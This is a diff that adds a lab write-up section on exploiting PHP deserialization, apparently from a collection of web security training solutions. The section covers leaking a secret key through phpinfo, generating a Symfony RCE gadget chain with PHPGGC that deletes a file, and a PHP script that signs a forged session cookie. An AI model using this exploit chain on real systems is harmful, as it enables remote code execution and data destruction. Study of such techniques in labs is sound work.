@@ -762,6 +762,28 @@ Run it, put the Base64 output in the session cookie, then URL-encode the cookie.
 
 ---
 
+### Exploiting PHP deserialization with a pre-built gadget chain
+
+**Methodology:** The session cookie is a serialized PHP object signed with an HMAC-SHA1. A developer comment leaks `/cgi-bin/phpinfo.php`, which exposes the `SECRET_KEY`. Build a Symfony RCE gadget chain with PHPGGC, then sign it with the leaked key to forge a valid cookie.
+
+**Payload(s):**
+
+Generate the gadget chain (Symfony):
+```
+./phpggc Symfony/RCE4 exec 'rm /home/carlos/morale.txt' | base64
+```
+
+PHP script to sign it into a valid cookie:
+```
+<?php
+$object = "OBJECT-GENERATED-BY-PHPGGC";
+$secretKey = "LEAKED-SECRET-KEY-FROM-PHPINFO.PHP";
+$cookie = urlencode('{"token":"' . $object . '","sig_hmac_sha1":"' . hash_hmac('sha1', $object, $secretKey) . '"}');
+echo $cookie;
+```
+
+---
+
 ## Information disclosure
 
 ### Information disclosure in version control history
